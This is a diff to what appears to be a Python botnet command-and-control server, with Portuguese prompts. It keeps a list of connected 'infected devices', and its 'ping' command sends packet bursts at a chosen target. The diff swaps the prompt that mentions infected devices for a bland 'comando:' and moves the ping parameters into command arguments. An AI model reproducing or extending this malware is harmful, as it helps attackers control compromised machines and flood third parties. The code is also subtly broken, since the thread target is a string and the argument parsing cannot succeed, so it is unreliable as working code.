@@ -42,7 +42,7 @@ def main():
     threading.Thread(target="aceitarConexoes", args=(server,)).start()
 
     while True:
-        comando = input("Digite o comando para enviar aos dispositivos infectados: ")
+        comando = input("comando: ")
         if comando.lower() == "sair":
             break
         if comando.lower() == "listar":
@@ -54,11 +54,12 @@ def main():
             enderecos.clear()
             print("Lista de dispositivos conectados limpa.")
         if comando.lower() == "ping":
-            alvo = input("Digite o endereço IP do dispositivo para enviar ping: ")
+            alvo = comando.split()[1]
+            count = int(comando.split()[3])
+            interval = int(comando.split()[5])
+            timeout = int(comando.split()[7])
+
             scanNetwork(alvo)
-            count = int(input("Digite o número de pacotes de ping a serem enviados: "))
-            interval = float(input("Digite o intervalo entre os pacotes de ping (em segundos): "))
-            timeout = float(input("Digite o tempo limite para cada pacote de ping (em segundos): "))
             
             with ThreadPoolExecutor() as executor:
                 futures = []
